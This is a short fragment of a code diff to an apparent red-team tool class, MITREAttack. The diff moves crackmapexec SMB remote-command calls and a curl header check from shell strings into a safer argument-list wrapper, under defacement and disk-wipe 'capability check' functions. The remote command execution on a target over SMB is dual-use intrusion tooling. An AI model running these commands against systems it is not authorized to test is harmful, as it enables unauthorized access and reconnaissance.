+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "dir C:\\\\inetpub\\\\wwwroot 2>nul"], fallback='SMB not accessible', timeout=30)
         self.results['T1491_001'] = output
         return output
 
     def T1491_002_external_defacement(self, target):
         self.log(f"[*] T1491.002: External defacement check on {target}")
-        output = self.run_command(f"curl -s -I http://{target}/ 2>/dev/null | head -10", timeout=15)
+        output = safe_exec.run_lines(["curl", "-s", "-I", f"http://{target}/"], head=10, timeout=15)
         self.results['T1491_002'] = output
         return output
 
@@ -1243,9 +1112,7 @@ class MITREAttack:
 
     def T1561_disk_wipe(self, target):
         self.log(f"[*] T1561: Disk wipe capability check on {target}")
-        output = self.run_command(
-            f"crackmapexec smb {target} -x 'wmic diskdrive get model,size 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30)
+        output = safe_exec.run_or(["crackmapexec", "smb", f"{target}", "-x", "wmic diskdrive get model,size 2>nul"], fallback='SMB not accessible', timeout=30)
         self.results['T1561'] = output
         return output
 
